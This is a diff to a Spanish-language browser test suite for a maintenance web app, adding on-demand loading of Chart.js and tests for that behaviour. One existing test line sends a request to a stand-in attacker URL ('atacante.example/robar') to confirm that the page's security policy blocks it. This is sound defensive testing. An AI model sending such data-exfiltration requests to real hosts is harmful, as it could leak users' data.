@@ -1824,7 +1824,9 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
     // scripts de fotos de Google; las gráficas vienen del propio sitio.
     const { ctx, p, errs } = await nuevaPagina(b);
     const r = await p.evaluate(async () => {
-      const out = { chart: typeof window.Chart === 'function', csp: !!document.querySelector('meta[http-equiv="Content-Security-Policy"]'),
+      // Chart.js se pide la primera vez que se dibuja una gráfica (auditoría R-02).
+      const cargo = await _cargarGraficas();
+      const out = { chart: cargo && typeof window.Chart === 'function', csp: !!document.querySelector('meta[http-equiv="Content-Security-Policy"]'),
         scriptLocal: [...document.scripts].some(s => /vendor\/chart-4\.4\.0\.umd\.js$/.test(s.src)), sinCdn: ![...document.scripts].some(s => /jsdelivr/.test(s.src)) };
       try { await fetch('https://atacante.example/robar'); out.fuera = 'pasó'; } catch (_) { out.fuera = 'bloqueado'; }
       try { await fetch(PROXY_URL + '/ping'); out.proxy = 'permitido'; } catch (_) { out.proxy = 'bloqueado'; }
@@ -2214,6 +2216,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
       ['EMP-1', '2026-03-01', 'SALIDA', '1', 'u', 't', 'OT-9', 'CB1', 'Salida automática por cierre de orden de trabajo', '6', '', '', '']]);
     fake.crear(invId, 'Config', [['clave'], ['']]);
     const r = await p.evaluate(async hoy => {
+      await _cargarGraficas(); // Chart.js se pide bajo demanda (auditoría R-02): aquí se revisan las gráficas
       const espera = ms => new Promise(x => setTimeout(x, ms));
       window.alert = () => {};
       googleAccessToken = 'SESS.x'; usuarioRol = 'admin'; operacionActual = 'zipaquira'; operacionAutenticada = true;
@@ -2665,6 +2668,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
     await p.click('#eqEmpVista button');
     await p.waitForFunction(() => !document.querySelector('#eqEmpVista button'));
     const r = await p.evaluate(async () => {
+      await _cargarGraficas(); // Chart.js se pide bajo demanda (auditoría R-02): aquí se revisan las gráficas
       const espera = ms => new Promise(x => setTimeout(x, ms));
       const out = { libro: GOOGLE_CONFIG.spreadsheetId, actual: document.getElementById('eqEmpActual').textContent.replace(/\s+/g, ' ').trim() };
       document.getElementById('equiposEmpresasOverlay').remove();
@@ -2943,6 +2947,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
     });
     fake.crear(id, 'ReporteCompresores', preparar.filasRc);
     const r = await p.evaluate(async ({ filasEntrega }) => {
+      await _cargarGraficas(); // Chart.js se pide bajo demanda (auditoría R-02): aquí se revisan las gráficas
       const espera = ms => new Promise(x => setTimeout(x, ms));
       const avisos = []; window.alert = m => avisos.push(String(m));
       googleAccessToken = 'SESS.x'; usuarioRol = 'admin'; currentUser = { name: 'Ana Prueba', email: 'ana@x', initials: 'AP' };
@@ -2994,6 +2999,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
     }, preparar);
     fake.crear(id, 'EntregaTurnoSala', preparar.filasEntrega);
     const r2 = await p.evaluate(async () => {
+      await _cargarGraficas(); // Chart.js se pide bajo demanda (auditoría R-02): aquí se revisan las gráficas
       const espera = ms => new Promise(x => setTimeout(x, ms));
       _invalidarCacheHoja(SH.entregaTurnoSala);
       const c = () => document.getElementById('varGraficas-entregasala');
@@ -4491,7 +4497,10 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
       out.z1.sinGraficas = await p.evaluate(async () => {
         const espera = ms => new Promise(x => setTimeout(x, ms));
         const original = window.Chart;
+        // Como si Chart.js no se hubiera podido bajar (sin señal): la app ya
+        // no lo vuelve a pedir hasta que vuelva la señal (auditoría R-02).
         window.Chart = undefined;
+        _cargaGraficas = Promise.resolve(false); _graficasFallaron = true;
         showPanel('cronograma'); cronMostrarSubTab('dashboard');
         const texto = id => document.getElementById(id).textContent.replace(/\s+/g, ' ').trim();
         for (let i = 0; i < 80 && !(/cumplimiento/.test(texto('cronDashResumen')) && /Cumplimiento/.test(texto('rc_cumpResumen'))); i++) await espera(100);
@@ -4507,6 +4516,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
         await renderDashboardCronograma();
         r.conLibreria = { aviso: aviso('chartCumplimientoTurnos'), dibujadas, alto: document.getElementById('chartCumplimientoTurnos').parentElement.style.height };
         window.Chart = original;
+        _cargaGraficas = null; _graficasFallaron = false;
         return r;
       });
       // Programa de Mantenimiento por año: el del año en curso si está
@@ -5366,8 +5376,7 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
       reloj.oculto === 'sin pintar' && /Abre a las|Quedan|Tiempo agotado/.test(reloj.visible), reloj);
     // V-04: cada gráfica dice qué muestra y sus datos principales.
     const graficas = await p.evaluate(async () => {
-      for (let i = 0; i < 30 && typeof Chart === 'undefined'; i++) await new Promise(x => setTimeout(x, 100));
-      _coloresGraficas();
+      await _cargarGraficas();
       const tarjeta = document.createElement('div');
       tarjeta.className = 'card';
       tarjeta.innerHTML = '<div class="card-head">Órdenes por estado</div><div class="card-body"><canvas id="gPrueba1"></canvas><canvas id="gPrueba2"></canvas></div>';
@@ -5572,6 +5581,61 @@ const JPG_B64 ='/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkS
     const esperados = errs.filter(e => !/del navegador|no válido|no es una función|^CSP: /.test(e));
     check('Auditoría S-03: sin errores de JS (fuera de los rechazos a propósito)', !esperados.length, esperados.slice(0, 2));
     await ctx.close();
+  }
+  {
+    // Auditoría R-02 (segunda parte): Chart.js no se baja al abrir la app;
+    // se pide la primera vez que una pantalla dibuja una gráfica, llega con
+    // los colores del tema y el nombre accesible, y si no se puede bajar la
+    // vista queda con su aviso, sin volver a pedirla en bucle (se reintenta
+    // al volver la señal).
+    // Se cuentan los pedidos de la página; el service worker también lo pide
+    // al instalarse (para tenerlo sin señal), y eso no es "abrir la app".
+    let bloquear = false;
+    const pedidos = [];
+    const { ctx, p, errs } = await nuevaPagina(b, { '**/vendor/chart-4.4.0.umd.js*': r => { if (!r.request().serviceWorker()) pedidos.push(bloquear ? 'bloqueado' : 'servido'); return bloquear ? r.abort() : r.continue(); } });
+    await p.waitForTimeout(500);
+    const alAbrir = await p.evaluate(() => ({ chart: typeof Chart, etiqueta: [...document.scripts].some(s => /chart-4\.4\.0/.test(s.src)) }));
+    const pedidosAlAbrir = pedidos.length;
+    const r = await p.evaluate(async () => {
+      const out = {};
+      let llamadas = 0;
+      out.listaAntes = _graficasListas(() => { llamadas++; });
+      for (let i = 0; i < 50 && typeof Chart === 'undefined'; i++) await new Promise(x => setTimeout(x, 100));
+      await new Promise(x => setTimeout(x, 50));
+      out.redibujos = llamadas;
+      out.chart = typeof Chart;
+      out.listaDespues = _graficasListas(() => { llamadas++; });
+      out.colores = Chart.defaults.color !== '#666' && !!Chart.registry.plugins.get('graficaAccesible');
+      out.otraVez = await _cargarGraficas();
+      return out;
+    });
+    check('Auditoría R-02: al abrir la app no se baja Chart.js; la primera gráfica lo pide, llega con los colores del tema y la vista se vuelve a dibujar',
+      alAbrir.chart === 'undefined' && !alAbrir.etiqueta && pedidosAlAbrir === 0 && r.listaAntes === false && r.redibujos === 1 && r.chart === 'function'
+      && r.listaDespues === true && r.colores && r.otraVez === true && pedidos.length === 1, { alAbrir, pedidosAlAbrir, r, pedidos });
+    await ctx.close();
+
+    // Sin poder bajarla: aviso, sin bucle, y otra vez al volver la señal.
+    bloquear = true; pedidos.length = 0;
+    const s = await nuevaPagina(b, { '**/vendor/chart-4.4.0.umd.js*': r => { if (!r.request().serviceWorker()) pedidos.push(bloquear ? 'bloqueado' : 'servido'); return bloquear ? r.abort() : r.continue(); } });
+    const sinLibreria = await s.p.evaluate(async () => {
+      let llamadas = 0;
+      const redibujar = () => { llamadas++; _graficasListas(redibujar); };
+      _graficasListas(redibujar);
+      const cargo = await _cargarGraficas();
+      await new Promise(x => setTimeout(x, 300));
+      return { cargo, llamadas, chart: typeof Chart };
+    });
+    const pedidosFallo = pedidos.length;
+    bloquear = false;
+    const alVolver = await s.p.evaluate(async () => {
+      window.dispatchEvent(new Event('online'));
+      return { cargo: await _cargarGraficas(), chart: typeof Chart };
+    });
+    check('Auditoría R-02: si Chart.js no se puede bajar, la vista se redibuja una vez (con su aviso) sin pedirla en bucle, y se reintenta al volver la señal',
+      sinLibreria.cargo === false && sinLibreria.llamadas === 1 && sinLibreria.chart === 'undefined' && pedidosFallo === 1
+      && alVolver.cargo === true && alVolver.chart === 'function', { sinLibreria, pedidosFallo, alVolver, pedidos });
+    check('Auditoría R-02 (gráficas): sin errores de JS', !errs.length && !s.errs.length, [...errs, ...s.errs].slice(0, 2));
+    await s.ctx.close();
   }
   {
     // Auditoría (N-01 y N-02): cada pantalla tiene su dirección (#/…); el
